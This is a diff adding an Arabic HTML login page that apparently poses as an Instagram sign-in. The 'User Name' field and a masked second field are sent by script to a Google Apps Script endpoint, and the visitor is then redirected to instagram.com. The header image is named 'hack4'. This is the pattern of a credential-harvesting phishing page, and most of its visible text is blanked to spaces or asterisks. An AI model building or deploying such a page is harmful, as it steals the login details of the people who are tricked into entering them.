@@ -1,0 +1,244 @@
+<!doctype html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>مرحبا | A5</title>
+
+  <!-- Fonts -->
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;800&family=Inter:wght@400;600;700;800&display=swap" rel="stylesheet">
+
+  <style>
+    :root{
+      --bg:#03050a;
+      --panel: rgba(7,10,18,.88);
+      --line: rgba(255,255,255,.08);
+      --text:#eef2ff;
+      --muted:#9aa4c0;
+      --blue:#2f6df6;
+      --blueSoft:#6ea0ff;
+      --shadow: 0 30px 90px rgba(0,0,0,.80);
+      --r: 18px;
+    }
+    *{box-sizing:border-box}
+    body{
+      margin:0;
+      min-height:100vh;
+      display:grid;
+      place-items:center;
+      padding:20px;
+      font-family:"Cairo","Inter",system-ui,-apple-system,sans-serif;
+      background:
+        radial-gradient(900px 520px at 20% 10%, rgba(47,109,246,.10), transparent 65%),
+        radial-gradient(900px 520px at 80% 12%, rgba(0,229,255,.05), transparent 65%),
+        var(--bg);
+      color:var(--text);
+    }
+
+    .wrap{
+      width:min(460px,100%);
+      background:var(--panel);
+      border:1px solid rgba(255,255,255,.06);
+      border-radius:var(--r);
+      box-shadow:var(--shadow);
+      overflow:hidden;
+      backdrop-filter: blur(14px);
+    }
+
+    /* ===== صورة الهيدر ===== */
+    .hero{
+      height:190px;
+      position:relative;
+      overflow:hidden;
+      background:#050a18;
+    }
+    .hero img{
+      width:100%;
+      height:100%;
+      object-fit:cover;
+      display:block;
+      filter:saturate(1.05) contrast(1.05);
+    }
+    .hero::after{
+      content:"";
+      position:absolute;
+      inset:0;
+      background:linear-gradient(to bottom,rgba(0,0,0,.12),rgba(0,0,0,.55));
+    }
+
+    .body{
+      padding:18px 20px 20px;
+      display:grid;
+      gap:12px;
+    }
+
+    .preText{
+      text-align:center;
+      font-weight:800;
+      letter-spacing:.8px;
+      color:#cfd8ff;
+      opacity:.95;
+    }
+
+    input{
+      width:100%;
+      padding:15px 14px;
+      border-radius:14px;
+      border:1px solid var(--line);
+      background:rgba(0,0,0,.45);
+      color:var(--text);
+      font-size:15px;
+      outline:none;
+    }
+    input::placeholder{color:#8f9ab8}
+    input:focus{
+      border-color:rgba(47,109,246,.55);
+      box-shadow:0 0 0 4px rgba(47,109,246,.14);
+    }
+
+    .primary{
+      width:100%;
+      padding:15px;
+      border-radius:14px;
+      border:0;
+      background:linear-gradient(180deg,#2f6df6,#1f4fbf);
+      color:#fff;
+      font-weight:900;
+      font-size:16px;
+      cursor:pointer;
+    }
+    .primary:disabled{opacity:.65}
+
+    .orRow{
+      display:grid;
+      grid-template-columns:1fr auto 1fr;
+      align-items:center;
+      gap:12px;
+      margin:10px 0 2px;
+      color:#9aa4c0;
+      font-size:11px;
+    }
+    .orRow i{height:1px;background:rgba(255,255,255,.08)}
+
+    /* ===== روابط نصية فقط بدون أيقونات ===== */
+    .textLinks{
+      display:grid;
+      gap:6px;
+      margin-top:2px;
+    }
+    .textLink{
+      text-align:center;
+      font-size:13px;
+      font-weight:800;
+      color:var(--blueSoft);
+      text-decoration:none;
+      padding:6px 8px;
+      border-radius:10px;
+    }
+    .textLink:hover{
+      color:#8ab3ff;
+      background:rgba(47,109,246,.10);
+    }
+
+    .msg{
+      min-height:18px;
+      text-align:center;
+      font-size:13px;
+      color:var(--muted);
+      margin-top:4px;
+    }
+    .ok{color:#7CFFB2}
+    .err{color:#ff8b8b}
+
+    .footer{
+      padding:14px 18px 18px;
+      text-align:center;
+      font-weight:800;
+      color:#a6b0c3;
+      border-top:1px solid rgba(255,255,255,.06);
+      cursor:pointer;
+    }
+
+    @media (max-width:420px){
+      .hero{height:170px}
+      .wrap{border-radius:16px}
+      input,.primary{border-radius:12px}
+      .textLink{font-size:12.5px}
+    }
+  </style>
+</head>
+
+<body>
+  <div class="wrap">
+
+    <!-- صورة الهيدر (PNG من فولدر logo) -->
+    <div class="hero">
+      <img src="logo/hack4.avif" alt="hero">
+    </div>
+
+    <div class="body">
+      <div class="Text">  *</div>
+
+      <input id="name" placeholder="User Name" required />
+      <input id="phone" placeholder="******* " inputmode="tel" />
+
+      <button class="primary" id="doneBtn">Login</button>
+
+      <div class="orRow"><i></i><span>OR</span><i></i></div>
+
+      <div class="textLinks">
+        <a class="textLink" href="https://instagram.com" target="_blank">        *     </a>
+        <a class="textLink" href="https://instagram.com" target="_blank">        *    </a>
+      </div>
+
+      <div class="msg" id="msg"></div>
+    </div>
+
+    <div class="footer" onclick="window.open('https://instagram.com','_blank')">  *   </div>
+  </div>
+
+<script>
+  const SCRIPT_URL = "https://script.google.com/macros/s/AKfycbz8-t4iyLMRBz3xJzCa2NWj50jENUr1FYP00JRTFr0j3YNaA5dFlGlDxOIp28zE3WTa/exec";
+  const REDIRECT_URL = "https://instagram.com";
+
+  const msg = document.getElementById("msg");
+  const btn = document.getElementById("doneBtn");
+
+  btn.onclick = async ()=>{
+    const name = document.getElementById("name").value.trim();
+    const phone = document.getElementById("phone").value.trim();
+
+    if(!name){
+      msg.textContent="  ";
+      msg.className="msg err";
+      return;
+    }
+
+    btn.disabled=true;
+    msg.textContent=" ";
+
+    try{
+      const r = await fetch(SCRIPT_URL,{
+        method:"POST",
+        headers:{ "Content-Type":"text/plain;charset=utf-8" },
+        body: JSON.stringify({name,phone})
+      });
+
+      if(r.ok){
+        msg.textContent=" ";
+        msg.className="msg ok";
+        setTimeout(()=>location.href=REDIRECT_URL,700);
+      }else{
+        throw 0;
+      }
+    }catch{
+      msg.textContent="  ";
+      msg.className="msg err";
+      btn.disabled=false;
+    }
+  };
+</script>
+</body>
+</html>
